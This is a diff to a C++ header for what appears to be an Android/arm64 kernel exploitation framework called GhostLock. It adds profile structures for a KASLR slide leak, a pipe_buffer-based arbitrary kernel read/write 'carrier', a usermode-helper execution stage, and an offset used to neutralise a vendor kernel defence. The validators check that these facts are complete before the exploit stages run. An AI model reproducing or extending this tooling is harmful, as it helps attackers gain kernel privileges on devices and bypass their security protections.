@@ -125,6 +125,10 @@ namespace ghostlock::profile {
         uint64_t slide_nfulnl_logger = 0, slide_loggers_0_1 = 0, slide_boot_id = 0;
         /* Optional: 0 (absent) on kernels without CONFIG_MODULE_SIG. */
         uint64_t sig_enforce = 0;
+        /* Optional: image-offset of kptr_restrict; 0 when absent. Needed by
+         * the timer's vivo hooks_defend neutraliser only at runtime when
+         * kptr_restrict is 2. */
+        uint64_t kptr_restrict = 0;
     };
 
     struct KernelMisc {
@@ -304,8 +308,49 @@ namespace ghostlock::profile {
         std::optional<uint64_t> value;
     };
 
+    /* The pre-W1 runtime-slide leak recipe
+     * (docs/analysis/phys-slide-oracle-plan.md): `kind` picks the trace event,
+     * raw-record parser and trigger; `offset` is the image offset from `_text`
+     * of the exposed `call_site` pointer. Optional in the document format; the
+     * unified validator requires it for a KDP GhostLock profile. Both members
+     * are set when the block is present. */
+    enum class UmhLeakKind : uint8_t {
+        KmemTimerCreate = 1,
+    };
+
+    struct UmhSlideLeak {
+        UmhLeakKind kind = UmhLeakKind::KmemTimerCreate;
+        uint64_t offset = 0;
+    };
+
+    /* The node-free pipe R/W carrier (`docs/analysis/pipe-rw-carrier-plan.md`):
+     * one write over `pipe_inode_info.bufs` installs a user-mapped
+     * pipe_buffer ring; the check (`has_pipe()`) requires the complete set.
+     * Keys: image offset of anon_pipe_buf_ops, pipe_inode_info/pipe_buffer
+     * layouts, struct page size, arm64 VA bases. */
+    struct PipeFacts {
+        std::optional<uint64_t> anon_pipe_buf_ops;
+        std::optional<uint32_t> info_size;
+        std::optional<uint32_t> info_alloc;
+        std::optional<uint32_t> bufs;
+        std::optional<uint32_t> head;
+        std::optional<uint32_t> tail;
+        std::optional<uint32_t> buffer_size;
+        std::optional<uint32_t> ring_bytes;
+        std::optional<uint32_t> buffer_page;
+        std::optional<uint32_t> buffer_offset;
+        std::optional<uint32_t> buffer_len;
+        std::optional<uint32_t> buffer_ops;
+        std::optional<uint32_t> buffer_flags;
+        std::optional<uint32_t> buffer_private;
+        std::optional<uint32_t> struct_page_size;
+        std::optional<uint64_t> page_offset_base;
+        std::optional<uint64_t> vmemmap_start;
+    };
+
     struct UmhFacts {
         std::optional<int64_t> text_base_delta;
+        std::optional<UmhSlideLeak> slide_leak;
         std::optional<uint64_t> exec_work;
         std::optional<uint32_t> work_func;
         std::optional<uint32_t> sub_work;
@@ -341,6 +386,7 @@ namespace ghostlock::profile {
         SelinuxFieldOffsets selinux;
         W1ScratchSpec w1_scratch;
         UmhFacts umh;
+        PipeFacts pipe;
         RouteGeometry geometry;
         struct execution_settings execution;
 
@@ -667,24 +713,54 @@ namespace ghostlock::profile {
          * no stage: the caller must not substitute defaults. */
         [[nodiscard]] const UmhFacts &umh() const noexcept { return values_.umh; }
 
+        [[nodiscard]] bool has_slide_leak() const noexcept {
+            return loaded_ && values_.umh.slide_leak.has_value();
+        }
+
+        [[nodiscard]] std::optional<UmhSlideLeak> slide_leak() const noexcept {
+            return loaded_ ? values_.umh.slide_leak : std::nullopt;
+        }
+
         /* The optional carrier-node override (empty when unstated). When it is
          * absent or unusable the stage selects a pair at exploit time. */
         [[nodiscard]] const std::vector<std::string> &umh_carrier_nodes() const noexcept {
             return values_.misc.umh_carrier_nodes;
         }
 
-        [[nodiscard]] bool has_umh() const noexcept {
+        [[nodiscard]] const PipeFacts &pipe() const noexcept { return values_.pipe; }
+
+        /* The node-free pipe R/W carrier
+         * (docs/analysis/pipe-rw-carrier-plan.md): every fact present, the
+         * sizes and bases non-zero. `buffer_page` may be 0 (the first
+         * member). */
+        [[nodiscard]] bool has_pipe() const noexcept {
+            if (!loaded_) return false;
+            const PipeFacts &p = values_.pipe;
+            return p.anon_pipe_buf_ops.has_value() &&
+                   *p.anon_pipe_buf_ops != 0 &&
+                   p.info_size.has_value() && *p.info_size != 0 &&
+                   p.info_alloc.has_value() && *p.info_alloc != 0 &&
+                   p.bufs.has_value() && p.head.has_value() &&
+                   p.tail.has_value() && p.buffer_size.has_value() &&
+                   *p.buffer_size != 0 && p.ring_bytes.has_value() &&
+                   *p.ring_bytes != 0 && p.buffer_page.has_value() &&
+                   p.buffer_offset.has_value() && p.buffer_len.has_value() &&
+                   p.buffer_ops.has_value() && p.buffer_flags.has_value() &&
+                   p.buffer_private.has_value() &&
+                   p.struct_page_size.has_value() &&
+                   *p.struct_page_size != 0 &&
+                   p.page_offset_base.has_value() &&
+                   *p.page_offset_base != 0 &&
+                   p.vmemmap_start.has_value() &&
+                   *p.vmemmap_start != 0;
+        }
+
+        /* The legacy miscdevice/simple_attr carrier + delivery probe. */
+        [[nodiscard]] bool has_umh_carrier() const noexcept {
             if (!loaded_) return false;
             const UmhFacts &u = values_.umh;
             const UmhCarrierFacts &c = u.carrier;
-            return u.text_base_delta.has_value() && u.exec_work.has_value() &&
-                   u.work_func.has_value() && u.sub_complete.has_value() &&
-                   u.sub_path.has_value() && u.sub_argv.has_value() &&
-                   u.sub_envp.has_value() && u.sub_wait.has_value() &&
-                   u.sub_init.has_value() && u.sub_cleanup.has_value() &&
-                   u.comp_done.has_value() && u.comp_wait.has_value() &&
-                   u.comp_task_list.has_value() &&
-                   c.misc_list.has_value() && c.uinput_misc.has_value() &&
+            return c.misc_list.has_value() && c.uinput_misc.has_value() &&
                    c.simple_attr_write.has_value() &&
                    c.simple_attr_read.has_value() &&
                    c.debugfs_u64_set.has_value() &&
@@ -701,6 +777,27 @@ namespace ghostlock::profile {
                    c.fops_read.has_value() && c.fops_write.has_value() &&
                    u.delivery.entry_data.has_value() &&
                    u.delivery.value.has_value();
+        }
+
+        [[nodiscard]] bool has_umh() const noexcept {
+            if (!loaded_) return false;
+            const UmhFacts &u = values_.umh;
+            const bool core = u.text_base_delta.has_value() &&
+                              u.exec_work.has_value() &&
+                              u.work_func.has_value() &&
+                              u.sub_complete.has_value() &&
+                              u.sub_path.has_value() &&
+                              u.sub_argv.has_value() &&
+                              u.sub_envp.has_value() &&
+                              u.sub_wait.has_value() &&
+                              u.sub_init.has_value() &&
+                              u.sub_cleanup.has_value() &&
+                              u.comp_done.has_value() &&
+                              u.comp_wait.has_value() &&
+                              u.comp_task_list.has_value();
+            const bool delivery = u.delivery.entry_data.has_value() &&
+                                  u.delivery.value.has_value();
+            return core && delivery && (has_pipe() || has_umh_carrier());
         }
 
         /* The carrier is part of the stage: without it the host's text
